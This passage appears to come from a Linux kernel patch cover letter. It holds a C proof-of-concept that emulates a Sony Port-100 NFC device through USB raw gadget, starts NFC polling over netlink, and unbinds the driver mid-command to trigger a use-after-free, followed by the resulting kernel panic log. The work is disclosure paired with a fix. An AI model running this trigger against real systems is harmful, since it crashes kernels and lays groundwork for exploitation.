+	rv = ioctl(ctx->fd, USB_RAW_IOCTL_INIT, &arg);
+	if (rv < 0)
+		return -1;
+	rv = ioctl(ctx->fd, USB_RAW_IOCTL_RUN, 0);
+	if (rv < 0)
+		return -1;
+
+	fprintf(stderr, "raw gadget running on %s\n", udc_name);
+	return 0;
+}
+
+static int wait_until_configured(struct port100_ctx *ctx, int timeout_sec)
+{
+	struct timespec start;
+
+	clock_gettime(CLOCK_MONOTONIC, &start);
+
+	while (!ctx->configured) {
+		struct usb_raw_control_event event;
+		struct timespec now;
+		int elapsed;
+		int rv;
+
+		memset(&event, 0, sizeof(event));
+		event.inner.length = sizeof(event.ctrl) + sizeof(event.data);
+		rv = ioctl(ctx->fd, USB_RAW_IOCTL_EVENT_FETCH, &event);
+		if (rv < 0)
+			return -1;
+
+		if (event.inner.type != USB_RAW_EVENT_CONTROL)
+			continue;
+
+		if (handle_control_event(ctx, &event.ctrl) < 0)
+			return -1;
+
+		clock_gettime(CLOCK_MONOTONIC, &now);
+		elapsed = (int)(now.tv_sec - start.tv_sec);
+		if (elapsed > timeout_sec)
+			return -1;
+	}
+
+	fprintf(stderr, "raw gadget configured: ep_in=%d ep_out=%d\n",
+		ctx->ep_in, ctx->ep_out);
+	return 0;
+}
+
+static int scan_nfc_indices(int *out, int max)
+{
+	DIR *d;
+	struct dirent *de;
+	int n = 0;
+
+	d = opendir("/sys/class/nfc");
+	if (!d)
+		return 0;
+
+	while ((de = readdir(d)) != NULL) {
+		if (strncmp(de->d_name, "nfc", 3) != 0)
+			continue;
+		if (n < max)
+			out[n++] = atoi(de->d_name + 3);
+	}
+
+	closedir(d);
+	return n;
+}
+
+static int wait_new_nfc_index(int baseline_max, int timeout_sec)
+{
+	int i;
+	for (i = 0; i < timeout_sec * 20; i++) {
+		int idx[64];
+		int n = scan_nfc_indices(idx, ARRAY_SIZE(idx));
+		int j;
+
+		for (j = 0; j < n; j++) {
+			if (idx[j] > baseline_max)
+				return idx[j];
+		}
+		usleep(50000);
+	}
+	return -1;
+}
+
+static int find_port100_iface(char *out, size_t out_sz)
+{
+	DIR *d;
+	struct dirent *de;
+
+	d = opendir("/sys/bus/usb/drivers/port100");
+	if (!d)
+		return -1;
+
+	while ((de = readdir(d)) != NULL) {
+		if (de->d_name[0] == '.')
+			continue;
+		if (!strchr(de->d_name, ':'))
+			continue;
+		snprintf(out, out_sz, "%s", de->d_name);
+		closedir(d);
+		return 0;
+	}
+
+	closedir(d);
+	return -1;
+}
+
+static int unbind_port100(void)
+{
+	char iface[128];
+	int fd;
+	size_t len;
+
+	if (find_port100_iface(iface, sizeof(iface)) < 0)
+		return -1;
+
+	fd = open("/sys/bus/usb/drivers/port100/unbind", O_WRONLY);
+	if (fd < 0)
+		return -1;
+
+	len = strlen(iface);
+	if (write(fd, iface, len) != (ssize_t)len) {
+		close(fd);
+		return -1;
+	}
+
+	close(fd);
+	return 0;
+}
+
+static int set_thread_realtime(int prio)
+{
+	struct sched_param sp;
+
+	memset(&sp, 0, sizeof(sp));
+	sp.sched_priority = prio;
+	return sched_setscheduler(0, SCHED_FIFO, &sp);
+}
+
+static void *hog_thread_fn(void *arg)
+{
+	struct hog_ctx *hog = arg;
+	cpu_set_t cpus;
+	struct sched_param sp;
+
+	CPU_ZERO(&cpus);
+	CPU_SET(hog->cpu, &cpus);
+	pthread_setaffinity_np(pthread_self(), sizeof(cpus), &cpus);
+
+	memset(&sp, 0, sizeof(sp));
+	sp.sched_priority = 90;
+	pthread_setschedparam(pthread_self(), SCHED_FIFO, &sp);
+
+	while (hog->run)
+		asm volatile("" : : : "memory");
+
+	return NULL;
+}
+
+static int nl_sock_open(uint32_t *seq_out)
+{
+	struct sockaddr_nl addr;
+	int fd;
+
+	fd = socket(AF_NETLINK, SOCK_RAW, NETLINK_GENERIC);
+	if (fd < 0)
+		return -1;
+
+	memset(&addr, 0, sizeof(addr));
+	addr.nl_family = AF_NETLINK;
+	addr.nl_pid = (uint32_t)getpid();
+	if (bind(fd, (struct sockaddr *)&addr, sizeof(addr)) < 0) {
+		close(fd);
+		return -1;
+	}
+
+	*seq_out = 1;
+	return fd;
+}
+
+static int nla_put(struct nlmsghdr *nlh, size_t maxlen, uint16_t type,
+		   const void *data, uint16_t len)
+{
+	size_t offset;
+	size_t attr_len;
+	size_t total_len;
+	struct nlattr *attr;
+
+	offset = NLMSG_ALIGN(nlh->nlmsg_len);
+	attr_len = sizeof(struct nlattr) + len;
+	total_len = offset + NLA_ALIGN(attr_len);
+	if (total_len > maxlen)
+		return -1;
+
+	attr = (struct nlattr *)((uint8_t *)nlh + offset);
+	attr->nla_type = type;
+	attr->nla_len = attr_len;
+	memcpy((uint8_t *)attr + sizeof(struct nlattr), data, len);
+	memset((uint8_t *)attr + attr_len, 0, NLA_ALIGN(attr_len) - attr_len);
+
+	nlh->nlmsg_len = total_len;
+	return 0;
+}
+
+static int nl_send_recv_ack(int fd, struct nlmsghdr *nlh)
+{
+	struct sockaddr_nl nladdr;
+	uint8_t buf[8192];
+	struct iovec iov;
+	struct msghdr msg;
+	uint32_t seq = nlh->nlmsg_seq;
+
+	memset(&nladdr, 0, sizeof(nladdr));
+	nladdr.nl_family = AF_NETLINK;
+
+	iov.iov_base = nlh;
+	iov.iov_len = nlh->nlmsg_len;
+
+	memset(&msg, 0, sizeof(msg));
+	msg.msg_name = &nladdr;
+	msg.msg_namelen = sizeof(nladdr);
+	msg.msg_iov = &iov;
+	msg.msg_iovlen = 1;
+
+	if (sendmsg(fd, &msg, 0) < 0)
+		return -1;
+
+	for (;;) {
+		ssize_t ret;
+		struct nlmsghdr *h;
+
+		ret = recv(fd, buf, sizeof(buf), 0);
+		if (ret < 0)
+			return -1;
+
+		for (h = (struct nlmsghdr *)buf; NLMSG_OK(h, ret);
+		     h = NLMSG_NEXT(h, ret)) {
+			if (h->nlmsg_seq != seq)
+				continue;
+			if (h->nlmsg_type == NLMSG_ERROR) {
+				struct nlmsgerr *err = (struct nlmsgerr *)NLMSG_DATA(h);
+				if (h->nlmsg_len < NLMSG_LENGTH(sizeof(*err)))
+					return -1;
+				if (err->error) {
+					errno = -err->error;
+					return -1;
+				}
+				return 0;
+			}
+		}
+	}
+}
+
+static int genl_get_family_id(int fd, uint32_t *seq_io, const char *name)
+{
+	uint8_t buf[8192];
+	struct nlmsghdr *nlh = (struct nlmsghdr *)buf;
+	struct genlmsghdr *ghdr;
+	struct sockaddr_nl nladdr;
+	struct iovec iov;
+	struct msghdr msg;
+	uint32_t seq = (*seq_io)++;
+
+	memset(buf, 0, sizeof(buf));
+	nlh->nlmsg_len = NLMSG_LENGTH(sizeof(*ghdr));
+	nlh->nlmsg_type = GENL_ID_CTRL;
+	nlh->nlmsg_flags = NLM_F_REQUEST | NLM_F_ACK;
+	nlh->nlmsg_seq = seq;
+	nlh->nlmsg_pid = (uint32_t)getpid();
+
+	ghdr = (struct genlmsghdr *)NLMSG_DATA(nlh);
+	ghdr->cmd = CTRL_CMD_GETFAMILY;
+	ghdr->version = 1;
+	ghdr->reserved = 0;
+
+	if (nla_put(nlh, sizeof(buf), CTRL_ATTR_FAMILY_NAME, name,
+		    (uint16_t)strlen(name) + 1) < 0)
+		return -1;
+
+	memset(&nladdr, 0, sizeof(nladdr));
+	nladdr.nl_family = AF_NETLINK;
+	memset(&msg, 0, sizeof(msg));
+	iov.iov_base = nlh;
+	iov.iov_len = nlh->nlmsg_len;
+	msg.msg_name = &nladdr;
+	msg.msg_namelen = sizeof(nladdr);
+	msg.msg_iov = &iov;
+	msg.msg_iovlen = 1;
+
+	if (sendmsg(fd, &msg, 0) < 0)
+		return -1;
+
+	for (;;) {
+		ssize_t ret = recv(fd, buf, sizeof(buf), 0);
+		struct nlmsghdr *h;
+		if (ret < 0)
+			return -1;
+
+		for (h = (struct nlmsghdr *)buf; NLMSG_OK(h, ret);
+		     h = NLMSG_NEXT(h, ret)) {
+			if (h->nlmsg_seq != seq)
+				continue;
+
+			if (h->nlmsg_type == NLMSG_ERROR) {
+				struct nlmsgerr *err = (struct nlmsgerr *)NLMSG_DATA(h);
+				if (err->error) {
+					errno = -err->error;
+					return -1;
+				}
+				return -1;
+			}
+
+			if (h->nlmsg_type == GENL_ID_CTRL) {
+				struct genlmsghdr *gh = (struct genlmsghdr *)NLMSG_DATA(h);
+				int rem = h->nlmsg_len - NLMSG_LENGTH(sizeof(*gh));
+				struct nlattr *attr = (struct nlattr *)((uint8_t *)gh +
+							       sizeof(*gh));
+				for (; rem >= (int)sizeof(*attr);
+				     attr = (struct nlattr *)((uint8_t *)attr +
+							NLA_ALIGN(attr->nla_len))) {
+					if (attr->nla_len < sizeof(*attr) || attr->nla_len > rem)
+						break;
+					if (attr->nla_type == CTRL_ATTR_FAMILY_ID) {
+						uint16_t id;
+						memcpy(&id,
+						       (uint8_t *)attr + sizeof(*attr),
+						       sizeof(id));
+						/* consume pending ACK */
+						nl_send_recv_ack(fd, nlh);
+						return id;
+					}
+					rem -= NLA_ALIGN(attr->nla_len);
+				}
+			}
+		}
+	}
+}
+
+static int nfc_genl_simple_cmd(int fd, uint32_t *seq_io, uint16_t fam_id,
+			       uint8_t cmd, uint32_t dev_idx,
+			       bool include_im_proto, uint32_t im_proto)
+{
+	uint8_t buf[1024];
+	struct nlmsghdr *nlh = (struct nlmsghdr *)buf;
+	struct genlmsghdr *gh;
+	uint32_t seq = (*seq_io)++;
+
+	memset(buf, 0, sizeof(buf));
+	nlh->nlmsg_len = NLMSG_LENGTH(sizeof(*gh));
+	nlh->nlmsg_type = fam_id;
+	nlh->nlmsg_flags = NLM_F_REQUEST | NLM_F_ACK;
+	nlh->nlmsg_seq = seq;
+	nlh->nlmsg_pid = (uint32_t)getpid();
+
+	gh = (struct genlmsghdr *)NLMSG_DATA(nlh);
+	gh->cmd = cmd;
+	gh->version = NFC_GENL_VERSION;
+	gh->reserved = 0;
+
+	if (nla_put(nlh, sizeof(buf), NFC_ATTR_DEVICE_INDEX, &dev_idx,
+		    sizeof(dev_idx)) < 0)
+		return -1;
+
+	if (include_im_proto) {
+		if (nla_put(nlh, sizeof(buf), NFC_ATTR_IM_PROTOCOLS, &im_proto,
+			    sizeof(im_proto)) < 0)
+			return -1;
+	}
+
+	return nl_send_recv_ack(fd, nlh);
+}
+
+static int retry_nfc_genl_simple_cmd(int fd, uint32_t *seq_io, uint16_t fam_id,
+				     uint8_t cmd, uint32_t dev_idx,
+				     bool include_im_proto, uint32_t im_proto,
+				     int attempts, int delay_ms)
+{
+	int i;
+	int rc;
+	int saved_errno = 0;
+
+	for (i = 0; i < attempts; i++) {
+		rc = nfc_genl_simple_cmd(fd, seq_io, fam_id, cmd, dev_idx,
+					 include_im_proto, im_proto);
+		if (!rc)
+			return 0;
+
+		saved_errno = errno;
+
+		if (i + 1 < attempts)
+			usleep((useconds_t)delay_ms * 1000);
+	}
+
+	errno = saved_errno ? saved_errno : EIO;
+	return -1;
+}
+
+int main(void)
+{
+	struct port100_ctx ctx;
+	pthread_t bulk_thr;
+	pthread_t hog_thr[8];
+	struct hog_ctx hogs[8];
+	int hog_count = 0;
+	int baseline[32];
+	int baseline_n;
+	int baseline_max = -1;
+	int port100_idx;
+	uint32_t nlseq = 1;
+	int nlfd = -1;
+	int fam_id;
+	int i;
+
+	memset(&ctx, 0, sizeof(ctx));
+	ctx.fd = -1;
+	ctx.ep_in = -1;
+	ctx.ep_out = -1;
+	ctx.running = true;
+	pthread_mutex_init(&ctx.lock, NULL);
+	pthread_cond_init(&ctx.cond, NULL);
+
+	baseline_n = scan_nfc_indices(baseline, ARRAY_SIZE(baseline));
+	for (i = 0; i < baseline_n; i++) {
+		if (baseline[i] > baseline_max)
+			baseline_max = baseline[i];
+	}
+	fprintf(stderr, "baseline nfc max idx=%d\n", baseline_max);
+
+	if (setup_raw_gadget(&ctx) < 0) {
+		perror("setup_raw_gadget");
+		return 1;
+	}
+
+	if (wait_until_configured(&ctx, 15) < 0) {
+		perror("wait_until_configured");
+		return 1;
+	}
+
+	if (pthread_create(&bulk_thr, NULL, bulk_thread_fn, &ctx) != 0) {
+		perror("pthread_create");
+		return 1;
+	}
+
+	port100_idx = wait_new_nfc_index(baseline_max, 15);
+	if (port100_idx < 0) {
+		fprintf(stderr, "failed to find new nfc device index\n");
+		goto out;
+	}
+	fprintf(stderr, "port100 nfc index = %d\n", port100_idx);
+
+	nlfd = nl_sock_open(&nlseq);
+	if (nlfd < 0) {
+		perror("nl_sock_open");
+		goto out;
+	}
+
+	fam_id = genl_get_family_id(nlfd, &nlseq, NFC_GENL_NAME);
+	if (fam_id < 0) {
+		perror("genl_get_family_id");
+		goto out;
+	}
+	fprintf(stderr, "nfc genl family id = %d\n", fam_id);
+
+	if (retry_nfc_genl_simple_cmd(nlfd, &nlseq, fam_id, NFC_CMD_DEV_UP,
+				      port100_idx, false, 0, 60, 100) < 0)
+		perror("NFC_CMD_DEV_UP");
+	else
+		fprintf(stderr, "NFC_CMD_DEV_UP ok\n");
+
+	if (retry_nfc_genl_simple_cmd(nlfd, &nlseq, fam_id,
+				      NFC_CMD_START_POLL, port100_idx,
+				      true, NFC_PROTO_JEWEL_MASK, 60, 100) < 0)
+		perror("NFC_CMD_START_POLL");
+	else
+		fprintf(stderr, "NFC_CMD_START_POLL ok\n");
+
+	pthread_mutex_lock(&ctx.lock);
+	if (!ctx.saw_in_comm_rf) {
+		struct timespec ts;
+		clock_gettime(CLOCK_REALTIME, &ts);
+		ts.tv_sec += 10;
+		pthread_cond_timedwait(&ctx.cond, &ctx.lock, &ts);
+	}
+	pthread_mutex_unlock(&ctx.lock);
+
+	if (!ctx.saw_in_comm_rf) {
+		fprintf(stderr, "did not observe IN_COMM_RF command\n");
+		goto out;
+	}
+
+	fprintf(stderr, "trigger point reached, unbinding port100\n");
+
+	for (i = 0; i < 2 && i < (int)ARRAY_SIZE(hogs); i++) {
+		hogs[i].run = true;
+		hogs[i].cpu = i;
+		if (pthread_create(&hog_thr[i], NULL, hog_thread_fn, &hogs[i]) == 0)
+			hog_count++;
+	}
+
+	set_thread_realtime(95);
+
+	if (unbind_port100() < 0)
+		perror("unbind_port100");
+	else
+		fprintf(stderr, "unbind requested\n");
+
+	/* give kernel some time to run disconnect path */
+	sleep(2);
+
+out:
+	for (i = 0; i < hog_count; i++)
+		hogs[i].run = false;
+	for (i = 0; i < hog_count; i++)
+		pthread_join(hog_thr[i], NULL);
+
+	ctx.running = false;
+	if (ctx.fd >= 0)
+		close(ctx.fd);
+	if (nlfd >= 0)
+		close(nlfd);
+	pthread_cancel(bulk_thr);
+	pthread_join(bulk_thr, NULL);
+	fprintf(stderr, "done\n");
+	return 0;
+}
+
+------END poc.c--------
+
+----BEGIN crash log----
+[  146.906029][    T8] usb 3-1: new high-speed USB device number 2 using dummy_hcd
+[  147.096700][    T8] usb 3-1: New USB device found, idVendor=054c, idProduct=06c1, bcdDevice= 0.01
+[  147.128607][    T8] port100 3-1:1.0: NFC: Sony NFC Port-100 Series attached (firmware v1.01)
+[  147.257864][    C1] port100 3-1:1.0: NFC: Urb failure (status -108)
+[  147.264911][ T9678] port100 3-1:1.0: NFC: A command is still in process
+[  147.266168][ T9678] port100 3-1:1.0: NFC: Sony Port-100 NFC device disconnected
+[  147.267189][ T9678] ------------[ cut here ]------------
+[  147.267880][ T9678] ODEBUG: free active (active state 0) object: ffff88801fdc50e8 object type: work_struct hint: port100_wq_cmd_complete+0x0/0x330
+[  147.270533][ T9678] WARNING: CPU: 1 PID: 9678 at lib/debugobjects.c:515 debug_print_object+0x19e/0x2a0
+[  147.272216][ T9678] CPU: 1 PID: 9678 Comm: poc Not tainted 6.6.113-gae5e8e39e063 #2
+[  147.295908][ T9678]  device_unbind_cleanup+0x19/0x1b0
+[  147.296551][ T9678]  device_release_driver_internal+0x4bf/0x610
+[  147.297317][ T9678]  unbind_store+0xf2/0x110
+[  147.317382][ T9678] Kernel panic - not syncing: kernel: panic_on_warn set ...
+[  147.372780][ T9678] Rebooting in 86400 seconds..
+
+-----END crash log-----
+
+Best regards,
+Yuqi Xu
+
+Yuqi Xu (1):
+  nfc: digital: fix use-after-free in unregister
+
+ drivers/nfc/nfcsim.c      |   8 ++-
+ drivers/nfc/port100.c     |   7 +++
+ drivers/nfc/st95hf/core.c |  13 +++--
+ drivers/nfc/trf7970a.c    | 104 +++++++++++++++++++++++++++++++-------
+ include/net/nfc/digital.h |  10 +++-
+ net/nfc/core.c            |   4 +-
+ net/nfc/digital_core.c    |  34 ++++++++++++-
+ 7 files changed, 153 insertions(+), 27 deletions(-)
+
+
+-- 
+2.56.1
